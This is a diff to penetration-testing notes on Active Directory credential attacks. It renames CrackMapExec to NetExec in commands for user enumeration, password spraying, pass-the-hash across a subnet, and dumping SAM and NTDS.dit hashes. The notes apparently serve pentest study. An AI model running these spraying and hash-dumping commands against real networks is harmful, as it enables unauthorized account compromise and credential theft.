@@ -179,7 +179,7 @@ The concept involves attempting a single password against multiple accounts. We 
 ```bash
 enum4linux -U [ip] | grep "user:" | cut -f2 -d"[" | cut -f1 -d"]"
 
-crackmapexec smb [ip] --users
+netexec smb [ip] --users
 
 rpcclient -U "" -N [ip]
 rpcclient $> enumdomusers
@@ -200,7 +200,7 @@ kerbrute userenum -d [domain] --dc [dc-ip] [wordlist]
 
 #### AD - SMB - Credentialed
 ```
-crackmapexec smb [ip] -u [username] -p [password] --users
+netexec smb [ip] -u [username] -p [password] --users
 ```
 
 #### Linux - Username Anarchy
@@ -228,13 +228,13 @@ Its very important to make customers aware of DoS attacks if the domain password
 
 #### AD - SMB - Credentialed
 ```bash
-crackmapexec smb [ip] -u [username] -p [password] --pass-pol
+netexec smb [ip] -u [username] -p [password] --pass-pol
 ```
 > this can also be done with the [[SMB & RPC#MSRPC / RPCclient|rpcclient]] with the `getdompwinfo` command
 
 #### AD - SMB - NULL Session
 SMB Null sessions can give us complete listings of users, groups, hosts, account attributes, and the domain password policy. They are incredibly dangerous and are often introduced by insecure configurations that have been kept even through upgrades.
-Tools like: [[enum4linux-ng]], [[CrackMapExec]], and [[SMB & RPC#MSRPC / RPCclient|rpcclient]] can all be used to interact with these NULL sessions.
+Tools like: [[enum4linux-ng]], [[Netexec]], and [[SMB & RPC#MSRPC / RPCclient|rpcclient]] can all be used to interact with these NULL sessions.
 ```bash
 rpcclient -U "" -N [ip]
 
@@ -279,9 +279,9 @@ for u in $(cat [users]);do rpcclient -U "$u%[password]" -c "getusername;quit" [i
 kerbrute passwordspray -d inlanefreight.local --dc [dc-ip] [users] [password]
 ```
 
-#### AD - SMB - Crackmapexec
+#### AD - SMB - Netexec
 ```bash
-sudo crackmapexec smb [ip] -u [users] -p [password] | grep +
+sudo netexec smb [ip] -u [users] -p [password] | grep +
 ```
 > The grep here means we ignore any login failures (prefix: `[*]`) as success cases are prefixed with `[+]`
 
@@ -309,7 +309,7 @@ The free Microsoft tool [Local Administrator Password Solution (LAPS)](https://w
 
 ### Spraying windows local admins with an NTLM Hash
 ```bash
-sudo crackmapexec smb --local-auth [subnet] -u administrator -H [hash] | grep +
+sudo netexec smb --local-auth [subnet] -u administrator -H [hash] | grep +
 ```
 > `--local-auth` means that we only attempt to login once on each machine, this avoids us LOCKING OUT USERS. Without this, the tool will attempt to authenticate via the domain, not the machine, which would quickly cause a lockout.
 
@@ -350,7 +350,7 @@ $ secretsdump -sam sam.save -security security.save -system system.save LOCAL
 
 We can then use a tool like [[Hashcat]] to offline crack the NT (*NTLM*) or LM hashes that have been dumped.
 
-![[CrackMapExec#Extracting Hashes from SAM Database]]
+![[Netexec#Extracting Hashes from SAM Database]]
 ### Attacking LSASS
 > Ref: [[Windows#LSASS]]
 
@@ -448,7 +448,7 @@ Once a collection of employee names has been gathered, tools like [Username Anar
 
 Above all, we want to try to minimise the amount of data we have in our lists to as specific as we can, reducing the compute time needed.
 
-Once we have prepared our list(s), we can launch the dictionary attack against the target domain controller with a tool like [[CrackMapExec]].
+Once we have prepared our list(s), we can launch the dictionary attack against the target domain controller with a tool like [[Netexec]].
 ```bash
 $ crackmapexc smb [target_ip] -u john.smith@company.com -p ./passwords.list
 ```
@@ -499,7 +499,7 @@ $ secretsdump -ntds NTDS.dit -system system.save LOCAL
 
 **Alternative Method using CME**
 ```bash
-$ crackmapexec smb [target_ip] -u [user] -p [pass] --ntds
+$ netexec smb [target_ip] -u [user] -p [pass] --ntds
 ```
 
 The NT hashes can then be cracked using [[Hashcat#Dictionary Attack|Hashcat]].
@@ -532,8 +532,8 @@ We can use a tool like Impacket's `PsExec` to execute a PtH attack.
 $ impacket-psexec <admin_user>@<target> -hashes :<hash>
 ```
 
-#### Pass the Hash with CrackMapExec
-![[CrackMapExec#Password Spraying a domain using Pass-the-Hash]]
+#### Pass the Hash with Netexec
+![[Netexec#Password Spraying a domain using Pass-the-Hash]]
 
 #### Pass the Hash with evil-winrm
 ![[Evil-Winrm#Pass-the-Hash]]
